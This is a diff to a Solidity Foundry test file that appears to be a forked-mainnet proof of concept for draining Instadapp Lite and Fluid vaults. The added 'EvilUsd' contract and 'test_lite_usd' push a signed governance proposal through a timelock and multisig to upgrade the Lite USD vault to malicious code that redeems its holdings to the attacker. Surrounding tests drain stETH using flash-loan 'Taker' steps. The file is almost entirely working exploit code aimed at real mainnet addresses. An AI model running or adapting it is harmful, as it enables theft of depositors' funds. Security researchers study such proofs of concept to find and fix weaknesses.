@@ -40,6 +40,11 @@ contract Evil2 {
         else part(S, Orc(0x8105f69D9C41644c6A0803fDA7D03Aa70996cFD9), T(0x12B54025C112Aa61fAce2CDB7118740875A566E9), T(address(0)));
         if (WETH.balanceOf(address(this)) > 0) WETH.transfer(to, WETH.balanceOf(address(this))); }
 }
+interface F4626 { function redeem(uint256, address, address) external returns (uint256); function balanceOf(address) external view returns (uint256); }
+interface LiteUsd { function upgradeToAndCall(address, bytes calldata) external payable; function getOwner() external view returns (address); function totalAssets() external view returns (uint256); }
+/// Takes the place of the Lite USD vault's code and cashes in what the vault lends on Fluid.
+contract EvilUsd { function proxiableUUID() external pure returns (bytes32) { return 0x360894a13ba1a3210667c828492db98dca3e2076cc3735a920a3ca505d382bbc; }
+    function take(address to) external { F4626 f = F4626(0x9Fb7b4477576Fe5B32be4C1843aFB1e55F251B33); f.redeem(f.balanceOf(address(this)), to, address(this)); } }
 /// Starts with nothing. Each step borrows Morpho's WETH for one transaction and pays it back from a loan of its own against the collateral it received.
 contract Taker {
     T constant WETH = T(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2); T constant WST = T(0x7f39C581F595B53c5cb19bD0b3f8dA6c935E2Ca0); T constant WE = T(0xCd5fE23C85820F7B72D0926FC9b05b43E359b7ee); T constant STETH = T(0xae7ab96520DE3A18E5e111B5EaAb095312D7fE84);
@@ -66,11 +71,11 @@ contract Fluid {
         evil = new Evil(ME); }
     function op() internal view returns (bytes memory) { string[] memory n = new string[](1); n[0] = "WSTETH-A"; address[] memory c = new address[](1); c[0] = address(evil); return abi.encodeCall(Reg.updateConnectors, (n, c)); }
     function propose(uint256 n) internal returns (bool ok) {
-        Action[] memory a = new Action[](2); a[0] = Action(address(LOCK), abi.encodeCall(Lock.schedule, (address(REG), 0, op(), bytes32(0), bytes32(uint256(7)), LOCK.getMinDelay())), 0, 0); a[1] = Action(address(LITE), abi.encodeCall(Lite.updateRebalancer, (who, true)), 0, 0);
+        Action[] memory a = new Action[](2); a[0] = Action(address(LOCK), abi.encodeCall(Lock.schedule, (aim, 0, aim == address(REG) ? op() : opUsd(), bytes32(0), bytes32(uint256(7)), LOCK.getMinDelay())), 0, 0); a[1] = Action(address(LITE), abi.encodeCall(Lite.updateRebalancer, (who, true)), 0, 0);
         Cast memory c = Cast(a, 0, int256(uint256(AVO.avoNonce())), 0, address(0), ""); Fwd memory f; bytes32 h = AVO.getSigDigestAuthorized(c, f); Sig[] memory s = new Sig[](n); for (uint256 i; i < n; i++) { (uint8 v, bytes32 x, bytes32 y) = vm.sign(ks[i], h); s[i] = Sig(abi.encodePacked(x, y, v), vm.addr(ks[i])); }
         vm.prank(ME); try AVO.castAuthorized(c, f, s) returns (bool r, string memory why) { ok = r; if (!r) emit log(why); } catch { ok = false; } }
     function run() internal returns (bool ok) {
-        bytes memory d = abi.encodeCall(Lock.execute, (address(REG), 0, op(), bytes32(0), bytes32(uint256(7)))); bytes32 h = EXEC.getTransactionHash(address(LOCK), 0, d, 0, 0, 0, 0, address(0), address(0), EXEC.nonce()); bytes memory s; for (uint256 i; i < 3; i++) { (uint8 v, bytes32 x, bytes32 y) = vm.sign(ks[i], h); s = abi.encodePacked(s, x, y, v); }
+        bytes memory d = abi.encodeCall(Lock.execute, (aim, 0, aim == address(REG) ? op() : opUsd(), bytes32(0), bytes32(uint256(7)))); bytes32 h = EXEC.getTransactionHash(address(LOCK), 0, d, 0, 0, 0, 0, address(0), address(0), EXEC.nonce()); bytes memory s; for (uint256 i; i < 3; i++) { (uint8 v, bytes32 x, bytes32 y) = vm.sign(ks[i], h); s = abi.encodePacked(s, x, y, v); }
         vm.prank(ME); try EXEC.execTransaction(address(LOCK), 0, d, 0, 0, 0, 0, address(0), payable(address(0)), s) returns (bool r) { ok = r; } catch { ok = false; } }
     function test_take_idle() public { require(propose(6)); vm.warp(block.timestamp + LOCK.getMinDelay()); require(run()); vm.prank(ME); LITE.vaultToProtocolDeposit(2, type(uint256).max); emit log_named_uint("without a loan, stETH taken at once", STETH.balanceOf(ME)); require(STETH.balanceOf(ME) > 1000 ether); }
     function test_one_key_short() public { require(!propose(5)); emit log("five of the six signatures: refused"); }
@@ -84,4 +89,7 @@ contract Fluid {
         while (n < 40 && (t.debt(A) > 1e8 || t.debt(S) > 1e8)) { uint256 d = (t.debt(A) > 1e8 ? t.debt(A) : t.debt(S)) * 1e18 / Orc(0x54586bE62E3c3580375aE3723C145253060Ca0C2).getAssetPrice(address(WETH)) * 10001 / 10000; try t.step(d < lent ? d : lent) { n++; } catch (bytes memory e) { emit log_named_uint("stopped, reason size", e.length); emit err(e); break; } }
         emit log_named_uint("steps", n); require(t.debt(A) < 1e8 && t.debt(S) < 1e8 && T(0x12B54025C112Aa61fAce2CDB7118740875A566E9).balanceOf(LITE.vaultDSA()) < 1e16, "left"); emit log_named_uint("gas of all steps", g - gasleft()); emit log_named_uint("vault's debt left on Aave, USD e8", t.debt(A)); emit log_named_uint("vault's debt left on Spark, USD e8", t.debt(S)); emit log_named_uint("the taker is worth, wei of ETH", worth(address(t))); }
     event err(bytes b); address who = ME;
+    address aim = address(REG); address usdEvil; address constant LUSD = 0x273DA948ACa9261043fbdb2a857BC255ECC29012; T constant USDC = T(0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48);
+    function opUsd() internal view returns (bytes memory) { return abi.encodeCall(LiteUsd.upgradeToAndCall, (usdEvil, abi.encodeCall(EvilUsd.take, (ME)))); }
+    function test_lite_usd() public { require(LiteUsd(LUSD).getOwner() == address(LOCK), "owner"); usdEvil = address(new EvilUsd()); aim = LUSD; emit log_named_uint("Lite USD vault's assets, millionths of USDC", LiteUsd(LUSD).totalAssets()); require(propose(6)); vm.warp(block.timestamp + LOCK.getMinDelay()); require(run(), "execute"); emit log_named_uint("taken, millionths of USDC", USDC.balanceOf(ME)); require(USDC.balanceOf(ME) > 9e12, "little"); }
 }
